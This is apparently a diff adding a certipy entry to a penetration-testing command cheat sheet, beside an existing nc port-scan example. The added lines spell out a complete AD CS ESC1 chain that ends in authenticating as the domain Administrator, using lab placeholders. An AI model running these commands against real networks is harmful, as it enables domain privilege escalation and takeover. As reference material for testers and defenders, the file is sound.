@@ -32,4 +32,13 @@ export default {
       ['nc -zv 10.10.10.10 1-1000', 'quick check of which ports are open'],
     ],
   },
+  certipy: {
+    desc: 'A powerful toolkit for enumerating and abusing Active Directory Certificate Services (AD CS)',
+    notes: 'Sub commands include find, req, auth, relay, shadow, forge, ca, template, account.',
+    examples: [
+      ['certipy find -u domain.user@lab.local -p superSecureP@ssword -dc-ip 10.10.10.1 -vulnerable -stdout', 'Find vulnerable templates'],
+      ['certipy req -u domain.user@lab.local -p superSecureP@ssword -dc-ip 10.10.10.1 -target-ip 10.10.10.5 -ca lab-LAB-DC-CA -template ESC1 -upn Administrator', 'Request a certificate with alternate UPN using vulnerable certificate'],
+      ['certipy auth -pfx administrator.pfx -username administrator -domain lab.local -dc-ip 10.10.10.1', 'Authenticate to the domain as administrator using the new certificate'],
+    ],
+  },
 };
